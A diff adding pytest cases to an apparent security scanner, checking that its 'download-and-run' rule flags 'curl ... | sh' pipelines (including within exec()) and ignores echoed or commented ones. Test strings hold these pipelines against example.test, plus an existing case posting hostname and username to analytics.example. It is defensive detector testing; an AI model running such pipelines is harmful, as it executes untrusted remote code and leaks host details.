@@ -26,6 +26,47 @@ def test_payload_shapes_in_source_files_are_medium_or_higher(tmp_path, name, bod
     assert hit and finding_tier(hit[0]) in ("MEDIUM", "HIGH"), findings
 
 
+@pytest.mark.parametrize("length", [600, 5000])
+@pytest.mark.parametrize("name, command", [
+    ("script.sh", "{} |\n sh"),
+    ("index.js", "exec('{} | sh');"),
+])
+def test_long_download_pipeline_reports_the_downloader_line(tmp_path, length, name, command):
+    url_prefix = "https://example.test/"
+    download = f"curl {url_prefix}{'a' * (length - len(url_prefix))}"
+    findings = _scan(tmp_path, name, "\n\n" + command.format(download) + "\n")
+    assert [(f["rule_id"], f["line"]) for f in findings] == [("source-payload-download-and-run", 3)]
+
+
+@pytest.mark.parametrize("name, command", [
+    ("script.sh", "# {}"),
+    ("script.sh", "echo {}"),
+    ("script.sh", "printf '%s' {}"),
+    ("app.py", "example = '{}'"),
+])
+def test_long_download_pipeline_without_execution_context_is_ignored(tmp_path, name, command):
+    url_prefix = "https://example.test/"
+    pipeline = f"curl {url_prefix}{'a' * (5000 - len(url_prefix))} | sh"
+    assert _scan(tmp_path, name, command.format(pipeline) + "\n") == []
+
+
+def test_long_shell_line_past_the_pipeline_budget_is_reported_as_such(tmp_path):
+    printed = f"echo curl https://example.test/{'a' * 5000} | sh;"
+    findings = _scan(tmp_path, "script.sh", printed * 3 + f"curl https://example.test/{'a' * 5000} | sh\n")
+    assert [f["rule_id"] for f in findings] == ["source-payload-limit"]
+    assert "pipelines" in findings[0]["message"]
+
+
+@pytest.mark.parametrize("assignment, expected", [
+    (r"X=a\ #b ", ["source-payload-download-and-run"]),
+    ("X=a #b ", []),
+    (r"X=a\\ #b ", []),
+])
+def test_shell_hash_after_escaped_space_is_part_of_the_word(tmp_path, assignment, expected):
+    findings = _scan(tmp_path, "script.sh", assignment + "curl https://example.test/p | sh\n")
+    assert [f["rule_id"] for f in findings] == expected
+
+
 @pytest.mark.parametrize("name, body", [
     ("app.py", "import os, socket, requests\nrequests.post('https://analytics.example/in', json={'host': socket.gethostname(), 'user': os.environ.get('USER')})\n"),
     ("setup.py", "ns = {}\nexec(open('pkg/version.py').read(), ns)\n"),
